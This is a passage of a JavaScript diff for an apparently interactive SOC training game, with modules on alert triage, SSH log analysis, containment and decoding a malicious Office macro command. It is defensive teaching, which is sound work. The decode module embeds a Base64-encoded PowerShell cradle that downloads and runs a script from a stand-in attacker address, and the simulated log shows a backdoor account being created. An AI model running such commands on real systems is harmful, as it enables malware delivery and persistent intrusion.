-            { id: 'm7', type: 'Cloud Data Exfiltration', title: 'Unauthorized Cloud Sync', difficulty: 'Intermediate', desc: 'Correlate high-volume outbound data flow with local sync tools.' },
-            { id: 'm8', type: 'Suspicious Persistence', title: 'Task Scheduler persistence', difficulty: 'Intermediate', desc: 'Find a hidden task designed to survive system reboots.' }
-        ];
+/* ===== Module 1: The queue (alert triage) ===== */
+MODULES.push({
+  id: 'm1', emo: '🚦', g: '#f59e0b', title: 'The queue', concept: 'Alert triage',
+  heading: 'The queue: ten alerts, and most of them are noise',
+  memo: ['MR', 'Maya R., shift lead', '"Welcome to the night shift. Our monitoring system, the SIEM, raised ten alerts since the evening team went home. Most alerts turn out to be harmless. Read the evidence on each one, escalate the real attacks and close the rest."'],
+  analogy: 'An emergency room <em>triage nurse</em> does not treat patients in the order they arrive, or by who is loudest. The nurse checks the evidence fast and sends the few in real danger to a doctor. Alert triage works the same way.',
+  tasks: [
+    ['open', 'Open an alert and read its evidence.'],
+    ['all', 'Make the right call on all ten alerts.'],
+  ],
+  hint: 'Ask two questions. Is there a normal reason on record, like a change ticket, a schedule or a trip? And did anything actually succeed?',
+  labLabel: 'Alert queue',
+  lab: `<div class="labhead"><b>Alert queue</b><span class="small" id="q1count"></span></div>
+    <div class="q1"><div class="alist" id="q1list" aria-label="Alerts"></div><div class="adet" id="q1det" aria-live="polite"></div></div>`,
+  init(API) {
+    const $ = API.$;
+    const A = [
+      { sev: 'High', t: '02:15', title: 'Many failed SSH logins, then a success', host: 'SRV-BACKUP-02', real: true,
+        ev: ['124 failed logins from <code>203.0.113.45</code> in about 3 minutes (root, admin, svc_backup)', 'Then: <b>Accepted password for svc_backup</b> from the same address', 'No change ticket. 203.0.113.45 is outside Northgate.'],
+        why: 'Guessing, then a success, means someone got in. You will work this case in <b>The evidence</b>.', miss: 'Read the second line again. After all those failures, what happened?' },
+      { sev: 'Critical', t: '02:02', title: 'Malware detected: EICAR test file', host: 'IT-LAB-03', real: false,
+        ev: ['File <code>eicar.com</code> found and quarantined', 'Change ticket <b>CHG-1180</b>: IT tests antivirus on lab PCs every month, tonight at 02:00', 'EICAR is a harmless file made only to trigger antivirus tests'],
+        why: 'Critical on screen, harmless in fact. The test was planned, and the file cannot do anything. A severity label is the tool\'s guess, not the answer.', miss: 'Who planned this, and can the file do any harm?' },
+      { sev: 'Medium', t: '01:40', title: 'Large upload to cloud storage', host: 'SRV-NAS-01', real: false,
+        ev: ['2.1 GB uploaded to the company\'s backup provider', 'Job <code>nightly-offsite</code> runs at 01:30 every night', 'Last 30 nights: 2.0 to 2.2 GB each night'],
+        why: 'Same job, same time, same size, same approved destination as every other night.', miss: 'Compare tonight with the last 30 nights.' },
+      { sev: 'Medium', t: '01:12', title: 'Sign-in from a new country', host: 'mpatel', real: false,
+        ev: ['mpatel signed in from Lisbon, Portugal', 'Travel calendar: mpatel is at a conference in Lisbon this week', 'One MFA prompt, approved on mpatel\'s registered phone'],
+        why: 'The trip is on record and MFA was approved once, on the registered phone. Close it, and note it in case anything else shows up for this account.', miss: 'Check the travel calendar and the MFA line.' },
+      { sev: 'Low', t: '01:00', title: 'Port scan on the server network', host: 'from 10.10.0.5', real: false,
+        ev: ['10.10.0.5 probed 1,200 ports on 40 servers', '10.10.0.5 is <b>VULN-SCAN-01</b>, the IT department\'s vulnerability scanner', 'Scheduled: every night, 01:00 to 03:00'],
+        why: 'This is our own scanner, on schedule. A scan from an unknown address would be a different story.', miss: 'Whose device is 10.10.0.5?' },
+      { sev: 'High', t: '00:20', title: 'Spike in web server errors', host: 'WEB-02', real: false,
+        ev: ['Errors jumped from 0 to 340 a minute at 00:10', 'Change ticket <b>CHG-1194</b>: a new version went live at 00:08', 'Errors stopped at 00:19 after the web team rolled it back'],
+        why: 'A bad update, already fixed by the team that made it. A problem, but not an attack.', miss: 'Look at the change ticket and when the errors stopped.' },
+      { sev: 'Low', t: '00:05', title: 'Web certificate expires in 7 days', host: 'events site', real: false,
+        ev: ['The security certificate for the events site expires on Dec 26', 'Automatic renewal is turned off'],
+        why: 'A real task, but not a security incident. Close it and send a ticket to IT so the site does not break next week.', miss: 'Is anyone attacking anything here?' },
+      { sev: 'Medium', t: '19:52', title: 'Unknown sign-in after a link click', host: 'lnguyen', real: true,
+        ev: ['19:43: lnguyen opened <code>micros0ft-support.com/login</code> from an email', '19:51: six MFA prompts denied, then one approved', '19:54: lnguyen signed in from <code>203.0.113.77</code>, not a Northgate address'],
+        why: 'A look-alike login page, then a stranger wore down the MFA prompts. Someone has Lee\'s password. You will trace it in <b>The phish</b>.', miss: 'Look closely at the web address, and count the MFA prompts.' },
+      { sev: 'High', t: '19:12', title: 'Repeated outbound connection', host: 'FIN-LT-07', real: true,
+        ev: ['Connects to <code>198.51.100.23</code> every 60 seconds since 19:10', 'Process: <code>svch0st.exe</code> in <code>C:\\Users\\Public</code> (a zero, not the letter o)', 'No other Northgate device talks to this address'],
+        why: 'A steady beat to an unknown server from a look-alike program name is malware checking in for orders. You will contain it in <b>Contain</b>.', miss: 'Look closely at the program name and where it lives.' },
+      { sev: 'Medium', t: '18:47', title: 'Word started PowerShell', host: 'HR-PC-12', real: true,
+        ev: ['<code>WINWORD.EXE</code> started <code>powershell.exe -W Hidden -enc …</code>', 'The user opened <code>Benefits_2027.docm</code> from an email at 18:45', 'Word has no normal reason to start a hidden PowerShell window'],
+        why: 'An Office file starting hidden, scrambled PowerShell is a classic malware pattern. You will decode it in <b>Decode</b>.', miss: 'Does a Word document ever need to start a hidden PowerShell window?' },
+    ];
+    const ans = API.data('q1ans') || {};
+    let cur = API.data('q1cur') || 0;
+    const ok = i => ans[i] !== undefined && (ans[i] === 'esc') === A[i].real;
+    function list() {
+      $('q1list').innerHTML = A.map((a, i) => { const d = ans[i] !== undefined, c = d ? (ok(i) ? 'ok' : 'no') : '';
+        return `<button type="button" class="al ${i === cur ? 'sel' : ''} ${c}" data-i="${i}" ${i === cur ? 'aria-current="true"' : ''}>
+          <span class="at"><b title="${esc(a.title)}">${a.title}</b><small><span class="sev ${a.sev}">${a.sev}</span>${a.t} · ${esc(a.host)}</small></span>
+          <span class="st">${d ? (ok(i) ? '✓' : '✗') : ''}</span>${d ? `<span class="vh">${ok(i) ? ' right call' : ' rethink'}</span>` : ''}</button>`; }).join('');
+      const n = A.filter((a, i) => ok(i)).length;
+      $('q1count').textContent = `${n} of ${A.length} right`;
+      if (n === A.length) API.mark('all');
+    }
+    function det() {
+      const a = A[cur], d = ans[cur], g = ok(cur), n = A.filter((x, i) => ok(i)).length;
+      const nextI = A.findIndex((x, i) => i > cur && !ok(i)), any = nextI >= 0 ? nextI : A.findIndex((x, i) => !ok(i));
+      $('q1det').innerHTML = `<div class="dh"><span class="sev ${a.sev}">${a.sev}</span><small>${a.t} · ${esc(a.host)}</small></div>
+        <h3>${a.title}</h3><p class="lblx">Evidence</p><ul class="ev">${a.ev.map(e => `<li>${e}</li>`).join('')}</ul>
+        <div class="dec"><button type="button" class="dbtn esc" data-a="esc" aria-pressed="${d === 'esc'}">⬆ Escalate: real attack</button>
+          <button type="button" class="dbtn cls" data-a="close" aria-pressed="${d === 'close'}">✓ Close: harmless</button></div>
+        ${d ? `<div class="fbk ${g ? 'ok' : 'no'}"><b>${g ? (a.real ? 'Right: escalate.' : 'Right: close it.') : 'Not quite.'}</b> ${g ? a.why : a.miss}</div>` : ''}
+        ${d && g && any >= 0 ? `<button type="button" class="go nexta" id="q1next">Next alert →</button>` : ''}
+        ${n === A.length ? '<p class="done1">All ten handled: four real attacks, six harmless. That ratio is normal. Continue to work the first case.</p>' : ''}`;
+      $('q1det').querySelectorAll('[data-a]').forEach(b => b.onclick = () => { ans[cur] = b.dataset.a; API.data('q1ans', ans); list(); det();
+        const nb = $('q1det').querySelector(`[data-a="${b.dataset.a}"]`); nb && nb.focus(); });
+      if ($('q1next')) $('q1next').onclick = () => pick(any, true);
+    }
+    function pick(i, focus) { cur = i; API.data('q1cur', i); list(); det(); API.mark('open');
+      if (focus) { const b = $('q1list').querySelector(`[data-i="${i}"]`); b && b.focus(); } }
+    $('q1list').addEventListener('click', e => { const b = e.target.closest('[data-i]'); if (b) pick(+b.dataset.i); });
+    list(); det();
+  }
+});
 
-        let state = { alerts: [], incidents: [], activeAlert: null, activeInc: null, paused: false, role: 'student', stats: { processed: 0, resolved: 0 } };
+/* ===== Module 2: The evidence (log analysis, indicators of compromise) ===== */
+MODULES.push({
+  id: 'm2', emo: '🔎', g: '#0284c7', title: 'The evidence', concept: 'Reading logs',
+  heading: 'The evidence: what does the server log say?',
+  memo: ['MR', 'Maya R., shift lead', '"The SSH alert on SRV-BACKUP-02 is real. Before anyone acts, we need facts: where the attack came from, which account they got into, when, and what they did inside. Everything you need is in this log."'],
+  analogy: 'A detective at a break-in <em>collects the evidence</em> before naming a suspect: the footprints, the forced lock, the time on the camera. In a SOC, those clues are called <em>indicators of compromise</em>, and they live in logs.',
+  tasks: [
+    ['ip', 'Find the address the attack came from.'],
+    ['acct', 'Find the account they broke into.'],
+    ['when', 'Find the moment they got in.'],
+    ['next', 'Find what they set up so they can come back.'],
+  ],
+  hint: 'Click words in the log. Watch for the words <b>Failed</b> and <b>Accepted</b>.',
+  labLabel: 'Server log investigation',
+  lab: `<div class="labhead"><b>auth.log</b><span class="small">SRV-BACKUP-02 · Dec 19 · click a word in the log</span></div>
+    <div class="e2"><div class="qbar" id="e2q" aria-live="polite"></div><div class="logv" id="e2log"></div>
+      <div class="slots" id="e2slots"></div></div>`,
+  init(API) {
+    const $ = API.$;
+    const L = [
+      '[[01:58:02|t]] sshd[2210]: Accepted publickey for [[kchen|kchen]] from [[10.20.4.33|kip]] port 52214',
+      '[[01:58:47|t]] sshd[2210]: Disconnected from user [[kchen|kchen]] [[10.20.4.33|kip]] port 52214',
+      '[[02:00:01|t]] CRON[2251]: ([[root|root]]) CMD (/opt/backup/nightly.sh)',
+      '[[02:11:03|t]] sshd[2307]: Failed password for [[root|root]] from [[203.0.113.45|aip]] port 40112',
+      '[[02:11:04|t]] sshd[2307]: Failed password for [[root|root]] from [[203.0.113.45|aip]] port 40118',
+      '[[02:11:06|t]] sshd[2309]: Failed password for invalid user [[admin|admin]] from [[203.0.113.45|aip]] port 40131',
+      '[[02:11:07|t]] sshd[2309]: message repeated 81 times: [ Failed password for invalid user [[admin|admin]] from [[203.0.113.45|aip]] ]',
+      '[[02:13:52|t]] sshd[2388]: Failed password for [[svc_backup|svcf]] from [[203.0.113.45|aip]] port 41790',
+      '[[02:13:53|t]] sshd[2388]: message repeated 38 times: [ Failed password for [[svc_backup|svcf]] from [[203.0.113.45|aip]] ]',
+      '[[02:14:09|tin]] sshd[2391]: Accepted password for [[svc_backup|svc]] from [[203.0.113.45|aip]] port 41877',
+      '[[02:14:31|t]] sudo: [[svc_backup|svc2]] : TTY=pts/0 ; USER=root ; COMMAND=[[/usr/sbin/useradd -m sysupdate|useradd]]',
+      '[[02:14:40|t]] sudo: [[svc_backup|svc2]] : TTY=pts/0 ; USER=root ; COMMAND=[[/usr/bin/passwd sysupdate|passwd]]',
+      '[[02:15:02|t]] sshd[2391]: Disconnected from user [[svc_backup|svc2]] [[203.0.113.45|aip]] port 41877',
+    ];
+    const Q = [
+      { k: 'ip', p: 'Which address did the attack come from?', ok: ['aip'], hl: ['aip'], slot: 'Attacker address', val: '203.0.113.45',
+        msg: 'Right. 203.0.113.45 failed again and again, then got in. It is outside Northgate, so it goes in the case file and on the block list.',
+        w: { kip: 'That is kchen, an IT admin, signing in from inside the network with a key, before the attack started. Normal.' }, def: 'Look for the address that fails again and again.' },
+      { k: 'acct', p: 'Which account did they get into?', ok: ['svc', 'svcf', 'svc2'], hl: ['svc'], slot: 'Account taken', val: 'svc_backup',
+        msg: 'Right. After 124 guesses: <b>Accepted password for svc_backup</b>. A guessable password on a service account.',
+        w: { root: 'They tried root, but every try failed.', admin: 'There is no admin account here ("invalid user"), so every try failed.', kchen: 'kchen signed in normally, before the attack.' }, def: 'Find the line that says Accepted for the attacker\'s address.' },
+      { k: 'when', p: 'At what time did they get in? Click the time.', ok: ['tin'], hl: ['tin'], slot: 'Got in at', val: '02:14:09',
+        msg: 'Right. 02:14:09 is when the attacker\'s session began. Anything svc_backup did after this could be the attacker.',
+        w: {}, def: 'Click the time at the start of the line that says <b>Accepted password</b> from 203.0.113.45.' },
+      { k: 'next', p: 'What did they set up so they could come back later?', ok: ['useradd'], hl: ['useradd'], slot: 'Back door', val: 'new account: sysupdate',
+        msg: 'Right. They used admin rights (sudo) to create a new account, <b>sysupdate</b>, then gave it a password. Even if svc_backup\'s password changes, sysupdate still works. This is called <b>persistence</b>.',
+        w: { passwd: 'Close. That sets a password for an account. Which account, and where did it come from?' }, def: 'Look at the commands run right after they got in.' },
+    ];
+    $('e2log').innerHTML = logHTML(L);
+    const step = () => Q.findIndex(q => !API.has(q.k));
+    function draw(fb) {
+      const i = step();
+      Q.forEach((q, j) => { if (API.has(q.k)) $('e2log').querySelectorAll('.tok').forEach(t => { if (q.hl.includes(t.dataset.k)) t.classList.add('hit'); }); });
+      $('e2slots').innerHTML = Q.map((q, j) => { const d = API.has(q.k);
+        return `<div class="slot ${d ? 'done' : j === i ? 'on' : ''}"><small>${j + 1}. ${q.slot}</small><b>${d ? esc(q.val) : '?'}</b></div>`; }).join('');
+      const q = Q[i];
+      $('e2q').innerHTML = i < 0
+        ? `<span class="qn">✓</span><div><b>Case file complete.</b><div class="qf ok">${fb || 'Next, the second real alert: a laptop still talking to the attacker. Continue to <b>Contain</b>.'}</div></div>`
+        : `<span class="qn">${i + 1}/4</span><div><b>${q.p}</b>${fb ? `<div class="qf ${fb.c}">${fb.t}</div>` : ''}</div>`;
+    }
+    $('e2log').addEventListener('click', e => {
+      const t = e.target.closest('.tok'); if (!t) return; const i = step(); if (i < 0) return;
+      const q = Q[i], k = t.dataset.k;
+      if (q.ok.includes(k)) { API.mark(q.k); flash(t, 'pop'); draw(step() < 0 ? q.msg : { c: 'ok', t: q.msg }); }
+      else { flash(t, 'miss'); draw({ c: 'no', t: q.w[k] || q.def }); }
+    });
+    draw();
+  }
+});
 
-        const UI = {
-            switchView(viewId) {
-                document.querySelectorAll('.tab-view').forEach(v => v.classList.add('hidden'));
-                document.querySelectorAll('.nav-link').forEach(l => l.classList.remove('active'));
-                const target = document.getElementById(`view-${viewId}`);
-                if (target) target.classList.remove('hidden');
-                document.querySelector(`.nav-link[data-tab="${viewId}"]`)?.classList.add('active');
-                if (viewId === 'dashboard') Engine.updateDashboard();
-                if (viewId === 'incidents') Engine.renderIncidents();
-            },
-            closeDrawer() { document.getElementById('alert-drawer')?.classList.add('drawer-hidden'); },
-            closeIncidentModal() { document.getElementById('incident-modal')?.classList.add('hidden'); },
-            notify(msg) {
-                const container = document.getElementById('toast-container');
-                const t = document.createElement('div');
-                t.className = "bg-slate-900 border border-slate-800 text-white text-[11px] px-8 py-4 rounded-2xl shadow-2xl font-black tracking-widest flex items-center gap-4 uppercase toast-animate";
-                t.innerHTML = `<div class="w-3 h-3 bg-sky-500 rounded-full"></div> ${msg.toUpperCase()}`;
-                container.appendChild(t);
-                setTimeout(() => t.remove(), 4000);
-            }
-        };
+/* ===== Module 3: Contain (containment) ===== */
+MODULES.push({
+  id: 'm3', emo: '🧯', g: '#dc2626', title: 'Contain', concept: 'Containment',
+  heading: 'Contain: cut off the attacker, keep the evidence',
+  memo: ['MR', 'Maya R., shift lead', '"The finance laptop, FIN-LT-07, is still checking in with the attacker\'s server every 60 seconds. Cut it off, but do not destroy the evidence. We still need to learn how it got in."'],
+  analogy: 'A patient with something contagious goes into an <em>isolation room</em>. They are not sent home, and they are not ignored. Doctors can still examine them, but they cannot infect anyone else.',
+  tasks: [
+    ['try', 'Choose an action and watch the next check-in.'],
+    ['best', 'Find the action that cuts off the attacker <b>and</b> keeps the evidence.'],
+    ['more', 'In <b>Next steps</b>, choose the two steps that come next.'],
+  ],
+  hint: 'Containment stops the damage from spreading. Cleanup comes later, after the evidence is safe.',
+  labLabel: 'Containment simulator',
+  lab: `<div class="labhead"><div class="tabs" role="tablist">
+        <button role="tab" id="c3tA" aria-selected="true">Contain the laptop</button>
+        <button role="tab" id="c3tB" aria-selected="false">Next steps</button></div></div>
+    <div class="tabpane" id="c3paneA">
+      <div class="acts" id="c3acts" role="group" aria-label="Containment actions"></div>
+      ${controlsHTML('c3', 'Choose an action above. Then watch what happens at the next check-in.')}
+      <div class="c3">
+        <div class="box" id="c3s1"><div class="lbl"><span class="num">1</span>FIN-LT-07 <small>finance laptop</small></div><div id="c3pc"></div></div>
+        <div class="ch"><span class="pk" id="c3k1"></span></div>
+        <div class="box" id="c3s2"><div class="lbl"><span class="num">2</span>Firewall</div><div id="c3fw"></div></div>
+        <div class="ch"><span class="pk" id="c3k2"></span></div>
+        <div class="box" id="c3s3"><div class="lbl"><span class="num">3</span>Attacker servers</div><div id="c3srv"></div></div>
+      </div>
+      <div class="box c3res" id="c3s4"><div class="lbl"><span class="num">4</span>Result</div><div id="c3out"></div></div>
+    </div>
+    <div class="tabpane" id="c3paneB" hidden>
+      <div class="m3b"><p class="qq"><b>FIN-LT-07 is isolated.</b> Choose the <b>two</b> steps that come next.</p>
+        <div class="opts" id="c3opts"></div>
+        <div class="fb"><button class="go" id="c3check" type="button">Check my choices</button></div>
+        <p class="why" id="c3why" aria-live="polite"></p></div>
+    </div>`,
+  init(API) {
+    const $ = API.$;
+    const ACT = {
+      power: { l: '🔌 Pull the power plug', act: 'You pull the plug. The laptop shuts off at once.',
+        next: 'No more check-ins. But everything in memory is gone too: the running malware, its connections and any keys it held.',
+        res: '<b>Stopped, but the best evidence is gone.</b> Memory is the first thing investigators collect, and it cannot be recovered after power-off.', out: ['yes', 'no'] },
+      isolate: { l: '🛡️ Isolate it with the EDR tool', act: 'You select <b>Isolate device</b> in the EDR tool, the security agent on every Northgate laptop. The laptop stays on, but now it can only talk to the security team.',
+        next: 'At the next check-in, the beacon never leaves the laptop. The malware is still running in memory, so the team can capture it.',
+        res: '<b>Best choice.</b> The attacker is cut off, and the evidence is kept for the investigation. This is containment done right.', out: ['yes', 'yes'] },
+      av: { l: '🧹 Run antivirus and delete what it finds', act: 'You start a full scan. It finds svch0st.exe and deletes it.',
+        next: 'The beacon stops, for now. The file and the clues about how it got in are deleted with it. If the scan missed a second piece, the attacker is still inside and knows you are looking.',
+        res: '<b>Not yet.</b> Cleanup comes after containment and evidence collection. Deleting first destroys clues and may miss part of the attack.', out: ['maybe', 'no'] },
+      block: { l: '🧱 Block 198.51.100.23 at the firewall', act: 'You add a firewall rule that blocks 198.51.100.23.',
+        next: 'The next check-in is blocked. Then the malware tries its backup server, <b>198.51.100.88</b>, and gets through. Malware often has more than one server.',
+        res: '<b>Not enough on its own.</b> Blocking one address helps, but the laptop is still infected and still talking to the attacker.', out: ['no', 'yes'] },
+    };
+    let A = null, P = null;
+    $('c3acts').innerHTML = Object.entries(ACT).map(([k, a]) => `<button type="button" class="act" data-a="${k}" aria-pressed="false">${a.l}</button>`).join('');
+    const base = { on: true, iso: false, proc: true, mem: true, fw: false };
+    function stateAt(a, k) {
+      const s = { ...base };
+      if (k === 'beat') return s;
+      if (a === 'power') { s.on = false; s.mem = false; }
+      if (a === 'isolate') s.iso = true;
+      if (a === 'av') { s.proc = false; s.mem = false; }
+      if (a === 'block') s.fw = true;
+      return s;
+    }
+    function render(s, k) {
+      const pend = k === 'act' || k === 'beat';
+      $('c3pc').innerHTML = `<ul class="pcl">
+        <li><span>Power</span><b class="${s.on ? '' : 'bad'}">${s.on ? '🟢 On' : '⚫ Off'}</b></li>
+        <li><span>Network</span><b class="${s.iso ? 'good' : ''}">${!s.on ? '—' : s.iso ? '🛡️ Isolated' : 'Connected'}</b></li>
+        <li><span><code>svch0st.exe</code></span><b class="${s.proc && s.on ? 'bad' : ''}">${!s.on ? 'Stopped' : s.proc ? 'Running' : 'Deleted'}</b></li>
+        <li><span>Memory evidence</span><b class="${s.mem ? 'good' : 'bad'}">${s.mem ? '✓ Kept' : '✗ Lost'}</b></li></ul>`;
+      $('c3fw').innerHTML = `<ul class="pcl"><li><span>Out to web</span><b>Allowed</b></li>${s.fw ? '<li><span>198.51.100.23</span><b class="good">Blocked</b></li>' : ''}</ul>`;
+      const hit1 = k === 'beat', hit2 = A === 'block' && !pend;
+      $('c3srv').innerHTML = `<ul class="pcl"><li><span><code>198.51.100.23</code></span><b class="${hit1 ? 'bad' : ''}">${hit1 ? 'Got a check-in' : 'Silent'}</b></li>
+        <li><span><code>198.51.100.88</code> <small>backup</small></span><b class="${hit2 ? 'bad' : ''}">${hit2 ? 'Got a check-in' : 'Silent'}</b></li></ul>`;
+    }
+    const OUT = { yes: ['✓', 'Yes', 'good'], no: ['✗', 'No', 'bad'], maybe: ['?', 'Not sure', 'warn'] };
+    function steps(a) { return [
+      { k: 'beat', cap: 'Every 60 seconds, <code>svch0st.exe</code> checks in with 198.51.100.23 to ask for orders. This is called a <b>beacon</b>.' },
+      { k: 'act', cap: ACT[a].act }, { k: 'next', cap: ACT[a].next }, { k: 'res', cap: ACT[a].res }]; }
+    function draw(i, fresh, spd) {
+      const st = P.steps[i], k = st.k; setCap(API, 'c3', i, P.steps.length, st.cap);
+      ['c3s1', 'c3s2', 'c3s3', 'c3s4'].forEach(x => $(x).classList.remove('on', 'bad'));
+      const s = stateAt(A, k); render(s, k);
+      const on = { beat: 'c3s3', act: 'c3s1', next: A === 'block' ? 'c3s3' : 'c3s1', res: 'c3s4' }[k]; $(on).classList.add('on');
+      if (k === 'beat' || (k === 'next' && A === 'block')) $(on).classList.add('bad');
+      if (k === 'res') {
+        const o = ACT[A].out;
+        $('c3out').innerHTML = `<div class="outs"><span class="o ${OUT[o[0]][2]}">${OUT[o[0]][0]} Attacker cut off: <b>${OUT[o[0]][1]}</b></span>
+          <span class="o ${OUT[o[1]][2]}">${OUT[o[1]][0]} Evidence kept: <b>${OUT[o[1]][1]}</b></span></div>`;
+        API.mark('try'); if (A === 'isolate') API.mark('best');
+      } else $('c3out').innerHTML = '<span class="wait">Waiting for the next check-in.</span>';
+      if (fresh) {
+        if (k === 'beat') { packet($('c3k1'), 'check-in', 'bad', 900 / spd); setTimeout(() => packet($('c3k2'), 'check-in', 'bad', 900 / spd), 700 / spd); }
+        if (k === 'next' && A === 'block') { packet($('c3k1'), 'check-in', 'bad', 900 / spd); setTimeout(() => packet($('c3k2'), 'to .88', 'bad', 900 / spd), 700 / spd); }
+      }
+    }
+    const dur = st => ({ beat: 3200, act: 3200, next: 4200, res: 3600 })[st.k];
+    wirePlayer(API, pids('c3'), () => P);
+    function idle() { enableCtl(API, 'c3', false); ['c3B', 'c3N', 'c3E'].forEach(x => $(x).disabled = true); render(base, 'idle');
+      $('c3srv').innerHTML = '<ul class="pcl"><li><span><code>198.51.100.23</code></span><b class="bad">Getting check-ins</b></li><li><span><code>198.51.100.88</code> <small>backup</small></span><b>Silent</b></li></ul>';
+      $('c3out').innerHTML = '<span class="wait">Choose an action above.</span>'; }
+    $('c3acts').addEventListener('click', e => { const b = e.target.closest('[data-a]'); if (!b) return; A = b.dataset.a;
+      $('c3acts').querySelectorAll('[data-a]').forEach(x => x.setAttribute('aria-pressed', x === b));
+      if (P) P.stop(); P = Player(API, { steps: steps(A), draw, dur, ids: pids('c3') }); enableCtl(API, 'c3', true); P.play(); });
+    idle();
+    // ---- next steps ----
+    const O = [
+      ['Block both 198.51.100.23 and 198.51.100.88 for every device', true, 'Yes. Other devices may be infected too. Blocking both servers protects all of them.'],
+      ['Wipe and reinstall the laptop right now', false, 'Not yet. Collect the evidence first. Rebuilding comes later, in recovery.'],
+      ['Search every device for connections to those two addresses', true, 'Yes. One infected laptop is rarely the only one. Finding the rest is called scoping.'],
+      ['Email all staff the attacker\'s addresses', false, 'Staff cannot act on IP addresses, and a company-wide email can tip off the attacker.'],
+    ];
+    const pick = new Set(API.data('c3pick') || []);
+    function opts(show) {
+      $('c3opts').innerHTML = O.map((o, i) => `<button type="button" class="opt ${show && pick.has(i) ? (o[1] ? 'right' : 'wrong') : ''} ${pick.has(i) ? 'on' : ''}" data-o="${i}" aria-pressed="${pick.has(i)}"><span class="cb">${pick.has(i) ? '☑' : '☐'}</span> ${o[0]}${show && pick.has(i) ? `<small>${o[2]}</small>` : ''}</button>`).join('');
+    }
+    $('c3opts').addEventListener('click', e => { const b = e.target.closest('[data-o]'); if (!b) return; const i = +b.dataset.o; pick.has(i) ? pick.delete(i) : pick.add(i); API.data('c3pick', [...pick]); opts(false); $('c3why').textContent = ''; });
+    $('c3check').onclick = () => { opts(true); const right = O.every((o, i) => o[1] === pick.has(i));
+      $('c3why').innerHTML = right ? '<span class="okc"><b>Right.</b> Contain, then scope: find out how far it spread before anyone cleans up.</span>'
+        : pick.size !== 2 ? 'Choose exactly two.' : '<span class="noc">Not quite.</span> Read the notes under your choices and try again.';
+      if (right) API.mark('more'); };
+    opts(API.has('more'));
+    if (API.has('more')) $('c3why').innerHTML = '<span class="okc"><b>Right.</b> Contain, then scope: find out how far it spread before anyone cleans up.</span>';
+    const tab = tabs(API, 'c3', ['A', 'B'], t => { if (t !== 'A' && P) P.pause(); });
+    tab(API.has('best') && !API.has('more') ? 'B' : 'A');
+  }
+});
 
-        const Engine = {
-            spawnAlert(specificType = null) {
-                if (state.paused && !specificType) return;
-                const type = specificType || Object.keys(ARTIFACT_POOLS)[Math.floor(Math.random() * Object.keys(ARTIFACT_POOLS).length)];
-                const alert = {
-                    id: 'ALT-' + Math.floor(Math.random()*9000+1000), time: new Date().toLocaleTimeString(), title: type,
-                    sev: (type === "C2 Beaconing Pattern" || type === "Ransomware Staging") ? "critical" : "high",
-                    asset: (type === "C2 Beaconing Pattern") ? "WKSTN-FIN-45" : (type === "Brute Force Attempt" ? "SRV-DC-01" : "SRV-APP-02"),
-                    artifacts: ARTIFACT_POOLS[type], status: 'New', logs: "SIEM: " + type + " detected."
-                };
-                state.alerts.unshift(alert);
-                Engine.renderAlerts();
-                Engine.logActivity(`DETECTION: ${alert.title}`, alert.sev);
-                Engine.updateDashboard();
-            },
+/* ===== Module 4: Decode (encoded PowerShell, persistence) ===== */
+MODULES.push({
+  id: 'm4', emo: '🧪', g: '#7c3aed', title: 'Decode', concept: 'Malicious commands',
+  heading: 'Decode: what was Word trying to run?',
+  memo: ['MR', 'Maya R., shift lead', '"At 18:47, Word on HR-PC-12 started a hidden PowerShell window. Word should never do that. The command is scrambled so it does not stand out. Decode it, then find how the attacker plans to survive a restart."'],
+  analogy: 'Base64 is like writing a note in a <em>different alphabet</em>, not locking it in a safe. It hides the message from a quick glance, but anyone with the alphabet chart can read it.',
+  tasks: [
+    ['decode', 'Decode the hidden PowerShell command.'],
+    ['what', 'Answer: what does the command do?'],
+    ['persist', 'In <b>Find what stays</b>, find the task that brings the attacker back after a restart.'],
+  ],
+  hint: 'Encoding is not encryption. There is no key, so anyone can decode it. Click any underlined word to learn what it means.',
+  labLabel: 'Command decoder and scheduled tasks',
+  lab: `<div class="labhead"><div class="tabs" role="tablist">
+        <button role="tab" id="d4tA" aria-selected="true">Decode the command</button>
+        <button role="tab" id="d4tB" aria-selected="false">Find what stays</button></div>
+      <span class="small">HR-PC-12</span></div>
+    <div class="tabpane" id="d4paneA"><div class="d4">
+      <div class="box ptree"><div class="lbl">Process tree</div><div class="logv" id="d4tree"></div></div>
+      <div class="box"><div class="lbl">Base64 decoder</div>
+        <textarea id="d4in" class="b64" spellcheck="false" aria-label="Base64 text to decode" placeholder="Paste Base64 here"></textarea>
+        <div class="fb"><button class="go alt" id="d4paste" type="button">Paste the encoded part</button><button class="go" id="d4go" type="button">Decode</button></div>
+        <div class="logv d4out" id="d4out" aria-live="polite"><span class="wait">The decoded text appears here.</span></div></div>
+      <div class="note4" id="d4note" aria-live="polite"><span class="wait">Click an underlined word to see what it means.</span></div>
+      <div class="m1q" id="d4q" hidden></div>
+    </div></div>
+    <div class="tabpane" id="d4paneB" hidden><div class="d4b">
+      <p class="qq">These programs start on their own on HR-PC-12. <b>Which one did the attacker add?</b></p>
+      <table class="tasks4"><thead><tr><th>Task name</th><th>Runs</th><th>What it runs</th><th>Created</th></tr></thead><tbody id="d4rows"></tbody></table>
+      <div class="fbk" id="d4why" aria-live="polite"><span class="wait">Select a row.</span></div></div></div>`,
+  init(API) {
+    const $ = API.$;
+    const B64 = 'SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA4ADAALwB1AC4AcABzADEAJwApAA==';
+    const NOTE = {
+      nop: '<b>-NoP</b> (NoProfile): skip the user\'s PowerShell settings, so nothing gets in the way.',
+      w: '<b>-W Hidden</b>: run with no window, so the user sees nothing.',
+      enc: '<b>-enc</b> (EncodedCommand): the command is written in Base64, so a quick look (or a simple filter) does not spot it. PowerShell stores it as UTF-16 text, which is why every other character decodes to nothing.',
+      docm: '<b>.docm</b> means a Word file with macros: small programs inside the document. Most Word files are .docx and cannot hold macros.',
+      iex: '<b>IEX</b> is short for Invoke-Expression: run this text as a command. Here it runs whatever gets downloaded, straight from memory, without saving a file.',
+      wc: '<b>New-Object Net.WebClient</b> makes a small web browser inside PowerShell.',
+      ds: '<b>DownloadString</b> fetches a web page as text. Here the "page" is a script.',
+      url: '<b>203.0.113.80</b> is the attacker\'s server, and <b>u.ps1</b> is the next stage of the attack. The address goes on the block list and in the case file.',
+    };
